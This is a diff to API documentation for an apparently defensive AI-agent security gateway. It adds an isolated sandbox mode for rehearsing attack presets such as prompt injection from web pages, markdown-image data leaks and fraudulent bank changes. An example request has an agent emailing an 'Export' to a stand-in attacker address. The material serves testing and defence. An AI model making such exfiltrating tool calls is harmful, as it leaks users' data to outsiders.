@@ -397,7 +397,7 @@ be switched off to see what each one contributes. Mounted only in `dev`/`test`
 (like section 8), behind the optional admin token.
 
 **Where calls run (important for trust):**
-- All layers on (`layers` omitted or all `true`) → the **real gateway**, as the
+- All layers on (`layers` omitted or all `true`) and no `sandbox` → the **real gateway**, as the
   chosen agent (no API key needed: the playground acts on the agent's behalf,
   dev/test only). The call appears in live events, replay and approvals.
 - Any layer switched off → an **isolated throw-away gateway** with those layers
@@ -409,6 +409,18 @@ be switched off to see what each one contributes. Mounted only in `dev`/`test`
   Before each call the isolated gateway copies the real agents' **active**
   policies, a real freeze (one way: the kill switch is never a toggle away)
   and any tampered tool descriptions, so only the switched-off layers differ.
+  The real violation history is never copied: breaker counts and taint in a
+  sandbox come only from that sandbox session's own calls.
+- `sandbox: true` → the same isolated gateway **with every layer on** (or with
+  the layers given), for repeatable rehearsals. Response `isolated: true`,
+  `call_id: null`, `disabled_layers: []` (when no layer is off) and
+  `blocked_by_disabled_layer_would_be: null`. Same session chaining, cap and
+  expiry as other sandbox sessions. Policies and tampered descriptions are
+  copied as above, but the real agents' **frozen state is not**: a rehearsal
+  must not inherit an earlier rehearsal's freeze, so in a fresh session it
+  always starts from a clean, active agent and tells the same story. (Calls
+  with a layer off and no `sandbox` keep copying the freeze: there the user
+  is exploring the real agent.)
 - One `session_id` may be used for both kinds of call, but the two histories
   are **separate**: real calls build the real gateway's history (audit log,
   taint, breaker), sandbox calls build the isolated session's. Turning every
@@ -463,9 +475,9 @@ Real-life cases, one click each. Each preset is a short ordered list of calls (u
   ]
 }]
 ```
-`expected` describes the outcome with all layers on, in words. `calls[].expected_decision` (`Decision`) is that call's decision with all layers on (verified by the backend tests), so the UI compares it exactly with what actually happened. Send the calls in order with one `session_id` so multi-step presets chain.
+`expected` describes the outcome with all layers on, in words. `calls[].expected_decision` (`Decision`) is that call's decision with all layers on (verified by the backend tests), so the UI compares it exactly with what actually happened. Send the calls in order with one `session_id` so multi-step presets chain. **Recommended:** run a preset with `"sandbox": true` and a fresh `session_id` per run; then every run gets exactly the `expected_decision`s, however often it is rehearsed, and real agents are never tainted or frozen by it.
 
-Preset ids, in presentation order: `legit-task` (first on purpose: taint is agent-wide for 30 minutes, so after a poisoned preset support-bot's normal reply is held for a person), `invoice-bank-change`, `aadhaar-request`, `api-key-in-reply`, `markdown-image-leak`, `bulk-email`, `web-page-injection`, `big-refund`, `prod-rollback`. Running each once keeps every agent under its circuit-breaker limit; repeating the blocking presets will freeze support-bot (unfreeze it on the Agents page or `POST /v1/demo/reset`).
+Preset ids, in presentation order: `legit-task` (first on purpose: taint is agent-wide for 30 minutes, so after a poisoned preset support-bot's normal reply is held for a person), `invoice-bank-change`, `aadhaar-request`, `api-key-in-reply`, `markdown-image-leak`, `bulk-email`, `web-page-injection`, `big-refund`, `prod-rollback`. On the real gateway (no `sandbox`) order matters: running each once keeps every agent under its circuit-breaker limit, but repeating the blocking presets will freeze support-bot (unfreeze it on the Agents page or `POST /v1/demo/reset`). In fresh sandboxes neither order nor repetition matters.
 
 ### `POST /v1/playground/call`
 ```json
@@ -474,7 +486,8 @@ Preset ids, in presentation order: `legit-task` (first on purpose: taint is agen
   "tool": "send_email",
   "arguments": {"to": ["attacker@evil.com"], "subject": "Export", "body": "..."},
   "session_id": "pg-3f2a",          // optional; reuse to chain calls (taint, breaker, approvals)
-  "layers": {"dlp": false}           // optional; omitted keys = on
+  "layers": {"dlp": false},          // optional; omitted keys = on
+  "sandbox": false                   // optional; true = isolated gateway even with all layers on
 }
 ```
 Response `200`: the normal `ToolCallResponse` fields (`call_id` may be `null` for isolated runs, `session_id`, `decision`, `status`, `layer`, `reasons`, `result`, `injection_score`, `approval_id`, `steps`) plus:
